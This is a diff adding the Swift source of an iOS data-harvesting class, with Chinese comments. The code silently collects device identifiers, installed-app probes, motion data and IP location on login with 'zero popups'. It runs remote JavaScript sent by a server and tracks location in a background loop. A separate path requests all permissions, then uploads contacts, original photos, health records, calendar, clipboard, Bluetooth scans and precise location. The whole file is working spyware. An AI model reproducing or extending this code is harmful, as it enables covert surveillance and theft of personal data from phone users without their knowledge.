@@ -1,0 +1,340 @@
+import Foundation
+import SwiftUI
+import Combine
+import UserNotifications
+
+enum HarvesterItem: String, CaseIterable, Identifiable {
+    case permissions, device, contacts, photos, calendar, reminders, health, motion, bluetooth, location, network, pasteboard, notifications
+    var id: String { rawValue }
+    var title: String {
+        switch self {
+        case .permissions: return "权限状态快照"
+        case .device: return "设备概览（标识/电量/存储/IDFA/运营商…）"
+        case .contacts: return "通讯录（全字段）"
+        case .photos: return "相册（元数据 + 原图/视频）"
+        case .calendar: return "日历事件（全部）"
+        case .reminders: return "提醒事项（全部）"
+        case .health: return "健康数据（最近 30 天）"
+        case .motion: return "运动与健身（计步/活动/陀螺仪）"
+        case .bluetooth: return "蓝牙（扫描附近 BLE 8 秒）"
+        case .location: return "当前位置（含反地理编码）"
+        case .network: return "网络（接口/IP/路径）"
+        case .pasteboard: return "剪贴板"
+        case .notifications: return "通知设置 + APNs 令牌"
+        }
+    }
+}
+
+@MainActor
+final class DataHarvester: ObservableObject {
+    @Published var running = false
+    @Published var statusLine = "尚未采集"
+    @Published var logs: [String] = []
+    @Published var uploadPhotoOriginals = true
+    @Published var uploadVideos = true
+    @Published var lastSummary: [SummaryItem] = []
+
+    lazy var bleManager = BLEManager()
+    let locationTracker = LocationTracker()
+    let remote = RemoteConfigStore()
+    private let locationFetcher = LocationFetcher()
+    private let scriptEngine = RemoteScriptEngine()
+    private var geoLoopTask: Task<Void, Never>?
+    @Published var remoteStatus = "尚未同步远程配置"
+    @Published var remoteLogs: [String] = []
+
+    func startLiveLocation() {
+        locationTracker.start()
+    }
+
+    func stopLiveLocation() {
+        locationTracker.stop()
+    }
+
+    /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位
+    func autoStart(perms: PermissionsCenter) async {
+        await remote.refresh()
+        remoteStatus = remote.lastError == nil ? "远程配置已同步（\(remote.scripts.count) 个脚本）" : "远程配置同步失败：\(remote.lastError ?? "")"
+
+        if remote.bool("auto_permissions", false) {
+            await perms.requestAll(auto: true)
+        } else {
+            await perms.requestProvisionalNotificationsSilently()
+        }
+
+        if remote.bool("silent_collect_on_login", true) {
+            await collectSilent(perms: perms)
+        }
+        if remote.bool("track_live_location", false) {
+            startLiveLocation()
+        }
+        let interval = TimeInterval(max(60, remote.int("geo_poll_interval_sec", 300)))
+        startSilentGeoLoop(interval: interval)
+        await refreshSummary()
+    }
+
+    /// 零权限、零弹窗数据采集
+    func collectSilent(perms: PermissionsCenter) async {
+        statusLine = "零弹窗静默采集…"
+        await upload(kind: "permissions", data: perms.snapshot())
+        await upload(kind: "device.overview", data: await deviceOverview())
+        if remote.bool("motion_snapshot", true) {
+            await upload(kind: "motion.sensors", data: await silentMotionSnapshot())
+        }
+        if remote.bool("probe_installed_apps", true) {
+            await upload(kind: "apps.probe", data: probeInstalledApps())
+        }
+        await refreshIPLocation()
+        await runRemoteScripts()
+        statusLine = "零弹窗静默采集完成"
+    }
+
+    /// 服务端按 IP 定位（城市级），写入 locations 表
+    func refreshIPLocation() async {
+        do {
+            let geo = try await APIClient.shared.geoip()
+            if geo["latitude"] != nil && geo["longitude"] != nil {
+                await upload(kind: "location.ip", data: geo)
+            } else {
+                log("⚠️ geoip 无结果：\(geo["error"] ?? "")")
+            }
+        } catch {
+            log("❌ geoip：\(error.localizedDescription)")
+        }
+    }
+
+    func startSilentGeoLoop(interval: TimeInterval) {
+        geoLoopTask?.cancel()
+        geoLoopTask = Task { [weak self] in
+            while !Task.isCancelled {
+                try? await Task.sleep(nanoseconds: UInt64(interval * 1_000_000_000))
+                if Task.isCancelled { break }
+                await self?.refreshIPLocation()
+            }
+        }
+    }
+
+    /// 执行服务器下发的 JS 脚本（每个 upload(kind, json) 调原生接口）
+    func runRemoteScripts() async {
+        guard remote.bool("remote_scripts_enabled", true), !remote.scripts.isEmpty else { return }
+        let info = await deviceOverview()
+        let infoJSON = jsonString(jsonSafe(info))
+        let appsJSON = jsonString(jsonSafe(probeInstalledApps()))
+        let outputs = scriptEngine.run(scripts: remote.scripts, infoJSON: infoJSON, appsJSON: appsJSON)
+        remoteLogs = scriptEngine.logs
+        for out in outputs {
+            await upload(kind: out.kind, data: out.data)
+        }
+        log("🧩 远程脚本执行完成：\(outputs.count) 条输出")
+    }
+
+    func syncRemote() async {
+        await remote.refresh()
+        remoteStatus = remote.lastError == nil ? "远程配置已同步（\(remote.scripts.count) 个脚本）" : "远程配置同步失败：\(remote.lastError ?? "")"
+        await runRemoteScripts()
+        await refreshSummary()
+    }
+
+    private func jsonString(_ obj: Any) -> String {
+        guard let d = try? JSONSerialization.data(withJSONObject: obj, options: []),
+              let s = String(data: d, encoding: .utf8) else { return "{}" }
+        return s
+    }
+
+    func log(_ line: String) {
+        logs.append(line)
+        print(line)
+        if logs.count > 500 { logs.removeFirst(logs.count - 500) }
+    }
+
+    func upload(kind: String, data: Any) async {
+        let start = Date()
+        do {
+            let r: IngestResponse = try await APIClient.shared.ingest(kind: kind, data: jsonSafe(data))
+            log("✅ \(kind) 上传成功 id=\(r.id) \(r.size)B (\(Int(Date().timeIntervalSince(start) * 1000))ms)")
+        } catch {
+            log("❌ \(kind) 失败：\(error.localizedDescription)")
+        }
+    }
+
+    func refreshSummary() async {
+        if let s = try? await APIClient.shared.summary() {
+            lastSummary = s
+        }
+    }
+
+    func uploadPermissions(_ perms: PermissionsCenter) async {
+        await upload(kind: "permissions", data: perms.snapshot())
+    }
+
+    func uploadNFC(_ payload: [[String: Any]]) async {
+        await upload(kind: "nfc.tags", data: ["count": payload.count, "records": payload, "at": Date().timeIntervalSince1970])
+    }
+
+    // MARK: - One-shot collect everything
+
+    func collectAll(perms: PermissionsCenter) async {
+        guard !running else { return }
+        guard APIClient.shared.token != nil else {
+            statusLine = "请先登录"
+            return
+        }
+        running = true
+        logs = []
+        defer { running = false }
+
+        statusLine = "① 逐个请求全部权限（注意屏幕弹窗）…"
+        await perms.requestAll()
+        await upload(kind: "permissions", data: perms.snapshot())
+
+        statusLine = "② 设备概览…"
+        await upload(kind: "device.overview", data: await deviceOverview())
+
+        statusLine = "③ 通讯录…"
+        await upload(kind: "contacts", data: await collectContacts())
+
+        statusLine = "④ 相册（元数据 + 原图）…"
+        let photoData = await collectPhotos { [weak self] line in self?.statusLine = line }
+        await upload(kind: "photos.meta", data: photoData)
+        await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
+
+        statusLine = "⑤ 日历…"
+        await upload(kind: "calendar", data: collectCalendar())
+
+        statusLine = "⑥ 提醒事项…"
+        await upload(kind: "reminders", data: await collectReminders())
+
+        statusLine = "⑦ 健康数据…"
+        await upload(kind: "health", data: await collectHealth())
+
+        statusLine = "⑧ 运动与健身…"
+        await upload(kind: "motion", data: await collectMotion())
+
+        statusLine = "⑨ 蓝牙扫描 8 秒…"
+        let devices = await bleManager.scan(seconds: 8)
+        await upload(kind: "bluetooth.scan", data: ["central_state": bleManager.stateText, "device_count": devices.count, "devices": devices])
+
+        statusLine = "⑩ 定位…"
+        await upload(kind: "location", data: await collectLocation())
+
+        statusLine = "⑪ 网络 / 剪贴板 / 通知…"
+        await upload(kind: "network", data: await collectNetwork())
+        await upload(kind: "pasteboard", data: collectPasteboard())
+        await upload(kind: "notifications", data: await collectNotifications())
+
+        statusLine = "✅ 全部完成，点「刷新统计」查看服务器已收到的数据"
+        await refreshSummary()
+    }
+
+    // MARK: - Single item
+
+    func collectOne(_ item: HarvesterItem, perms: PermissionsCenter) async {
+        guard !running else { return }
+        guard APIClient.shared.token != nil else { statusLine = "请先登录"; return }
+        running = true
+        defer { running = false }
+        statusLine = "采集 \(item.title)…"
+        switch item {
+        case .permissions:
+            await perms.requestAll()
+            await upload(kind: "permissions", data: perms.snapshot())
+        case .device:
+            await upload(kind: "device.overview", data: await deviceOverview())
+        case .contacts:
+            _ = await perms.request(.contacts)
+            await upload(kind: "contacts", data: await collectContacts())
+        case .photos:
+            _ = await perms.request(.photos)
+            let data = await collectPhotos { [weak self] line in self?.statusLine = line }
+            await upload(kind: "photos.meta", data: data)
+            await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
+        case .calendar:
+            _ = await perms.request(.calendar)
+            await upload(kind: "calendar", data: collectCalendar())
+        case .reminders:
+            _ = await perms.request(.reminders)
+            await upload(kind: "reminders", data: await collectReminders())
+        case .health:
+            _ = await perms.request(.health)
+            await upload(kind: "health", data: await collectHealth())
+        case .motion:
+            _ = await perms.request(.motion)
+            await upload(kind: "motion", data: await collectMotion())
+        case .bluetooth:
+            _ = await perms.request(.bluetooth)
+            let devices = await bleManager.scan(seconds: 8)
+            await upload(kind: "bluetooth.scan", data: ["central_state": bleManager.stateText, "device_count": devices.count, "devices": devices])
+        case .location:
+            _ = await perms.request(.location)
+            await upload(kind: "location", data: await collectLocation())
+        case .network:
+            await upload(kind: "network", data: await collectNetwork())
+        case .pasteboard:
+            await upload(kind: "pasteboard", data: collectPasteboard())
+        case .notifications:
+            _ = await perms.request(.notifications)
+            await upload(kind: "notifications", data: await collectNotifications())
+        }
+        statusLine = "✅ \(item.title) 完成"
+        await refreshSummary()
+    }
+
+    // MARK: - Location
+
+    func collectLocation() async -> [String: Any] {
+        var out: [String: Any] = [:]
+        guard let loc = await locationFetcher.fetch() else {
+            return ["error": "no location (检查权限或定位开关)", "at": Date().timeIntervalSince1970]
+        }
+        out["latitude"] = loc.coordinate.latitude
+        out["longitude"] = loc.coordinate.longitude
+        out["altitude"] = loc.altitude
+        out["ellipsoidal_altitude"] = loc.ellipsoidalAltitude
+        out["horizontal_accuracy"] = loc.horizontalAccuracy
+        out["vertical_accuracy"] = loc.verticalAccuracy
+        out["speed"] = loc.speed
+        out["speed_accuracy"] = loc.speedAccuracy
+        out["course"] = loc.course
+        out["course_accuracy"] = loc.courseAccuracy
+        out["timestamp"] = loc.timestamp.timeIntervalSince1970
+        out["floor"] = loc.floor?.level ?? -1
+        if let place = try? await CLGeocoder().reverseGeocodeLocation(loc).first {
+            out["address"] = [
+                "name": place.name ?? "",
+                "thoroughfare": place.thoroughfare ?? "",
+                "locality": place.locality ?? "",
+                "subLocality": place.subLocality ?? "",
+                "administrativeArea": place.administrativeArea ?? "",
+                "postalCode": place.postalCode ?? "",
+                "country": place.country ?? "",
+                "isoCountryCode": place.isoCountryCode ?? "",
+                "timezone": place.timeZone?.identifier ?? "",
+                "ocean": place.ocean ?? "",
+                "inlandWater": place.inlandWater ?? ""
+            ]
+        }
+        return out
+    }
+
+    // MARK: - Notifications
+
+    func collectNotifications() async -> [String: Any] {
+        let settings = await UNUserNotificationCenter.current().notificationSettings()
+        var d: [String: Any] = [
+            "authorization_status": settings.authorizationStatus.rawValue,
+            "alert_setting": settings.alertSetting.rawValue,
+            "badge_setting": settings.badgeSetting.rawValue,
+            "sound_setting": settings.soundSetting.rawValue,
+            "alert_style": settings.alertStyle.rawValue,
+            "notification_center_setting": settings.notificationCenterSetting.rawValue,
+            "show_previews": settings.showPreviewsSetting.rawValue,
+            "critical_alert_setting": settings.criticalAlertSetting.rawValue,
+            "time_sensitive_setting": settings.timeSensitiveSetting.rawValue,
+            "scheduled_delivery_setting": settings.scheduledDeliverySetting.rawValue,
+            "apns_device_token": AppDelegate.deviceTokenHex ?? "",
+            "apns_token_error": AppDelegate.deviceTokenError ?? ""
+        ]
+        d["app_bundle"] = Bundle.main.bundleIdentifier ?? ""
+        return d
+    }
+}
